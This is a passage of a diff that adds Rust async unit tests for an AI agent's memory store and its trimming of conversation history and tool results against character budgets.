+
+    #[tokio::test]
+    async fn an_empty_reply_gives_its_memories_back() {
+        let tmp = TempDir::new("agentmem-empty");
+        let store = kayak_store(&tmp);
+        let mut cfg = Config::default();
+        cfg.memory.prompt_budget_chars = 0;
+        let provider = ScriptedProvider::sequence(vec![
+            Reply::ok(vec![done(StopReason::EndTurn)]),
+            answer("ok"),
+        ]);
+        let mut agent = Agent::new(
+            Arc::new(cfg),
+            provider.clone(),
+            echo_registry(),
+            Some(store),
+            None,
+        );
+        let ask = "tell me about the kayak trip to Halong";
+        run(&mut agent, ask).await.0.unwrap();
+        assert!(agent.history().is_empty());
+        run(&mut agent, ask).await.0.unwrap();
+        assert!(injected(&provider, 1));
+    }
+
+    #[tokio::test]
+    async fn shortening_old_results_can_avoid_dropping_turns() {
+        let mut cfg = Config::default();
+        cfg.agent.max_history_chars = 30_000;
+        let provider = ScriptedProvider::new(|_, _| answer("ok"));
+        let mut agent = agent_with(cfg, provider, echo_registry());
+        // A small turn, then a long one with eight rounds of 5,000 characters: 40,000 in all.
+        let mut h = vec![Message::user_text("hi"), Message::assistant_text("hello")];
+        h.extend(tool_history(8, 5_000));
+        h.push(Message::assistant_text("done"));
+        agent.history = h;
+        agent.trim();
+        // Four stubbed results and four whole ones fit: nothing was dropped.
+        assert_eq!(agent.history().len(), 20);
+        assert!(agent.archive.is_empty());
+        assert_eq!(
+            result_lens(agent.history())
+                .iter()
+                .filter(|&&l| l < 600)
+                .count(),
+            4
+        );
+    }
+
+    #[tokio::test]
+    async fn a_single_huge_turn_is_kept_whole_by_the_size_trim() {
+        let mut cfg = Config::default();
+        cfg.agent.max_history_chars = 10_000;
+        let provider = ScriptedProvider::new(|_, _| answer("ok"));
+        let mut agent = agent_with(cfg, provider, echo_registry());
+        let mut h = tool_history(8, 5_000);
+        h.push(Message::assistant_text("done"));
+        let len = h.len();
+        agent.history = h;
+        agent.trim();
+        assert_eq!(agent.history().len(), len, "the only turn stays");
+        assert_valid(agent.history());
+        assert_eq!(agent.history().last().unwrap().text(), "done");
+    }
+
+    #[test]
+    fn archive_form_skips_the_failed_reply_note() {
+        let kept = archive_form(vec![
+            Message::user_text("do it"),
+            Message::assistant_text(FAILED_AFTER_TOOLS_NOTE),
+        ]);
+        assert_eq!(kept.len(), 1);
     }
 }
